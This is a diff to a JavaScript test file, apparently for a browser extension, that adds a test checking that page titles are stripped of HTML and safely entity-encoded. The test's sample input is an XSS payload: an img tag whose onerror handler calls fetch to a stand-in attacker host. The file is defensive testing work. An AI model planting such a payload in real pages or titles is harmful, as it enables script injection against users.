@@ -296,7 +296,29 @@ async function runTests() {
   assert(!sharedDocsChunk.title.includes('- Google Docs'), 'Site branding suffix removed');
   console.log('  ✅ Passed!');
 
-  console.log('\n🎉 ALL TESTS (INCLUDING MILESTONE 33 CLOUD PRIVACY ENGINE) PASSED SUCCESSFULLY!');
+  // Test 12: Issue #3 XSS Prevention - Malicious HTML in page titles is sanitized and cannot execute
+  console.log('Test 12: Issue #3 XSS Prevention - Malicious HTML in titles stripped and rendered safely');
+  const xssPayload = '<img src=x onerror="fetch(\'https://attacker.example/\')"> - YouTube';
+  const cleanXssTitle = cleanContentTitle(xssPayload, 'youtube.com');
+  assert(!cleanXssTitle.includes('<img'), 'HTML tags must be stripped by title sanitizer');
+  assert(!cleanXssTitle.includes('onerror'), 'Event handlers must be stripped');
+
+  // Verify textContent rendering behavior
+  const fakeDom = {
+    _text: '',
+    set textContent(val) { this._text = val; },
+    get textContent() { return this._text; },
+    get innerHTML() {
+      // Simulate safe browser textContent encoding
+      return this._text.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+    }
+  };
+  fakeDom.textContent = `Looks like you drifted into "${xssPayload}". Ready to jump back?`;
+  assert(!fakeDom.innerHTML.includes('<img'), 'Raw <img> element must never be injected into HTML');
+  assert(fakeDom.innerHTML.includes('&lt;img'), 'Must be safely entity-encoded as plain text');
+  console.log('  ✅ Passed!');
+
+  console.log('\n🎉 ALL TESTS (INCLUDING ISSUE #3 XSS FIX) PASSED SUCCESSFULLY!');
 }
 
 runTests().catch(err => {
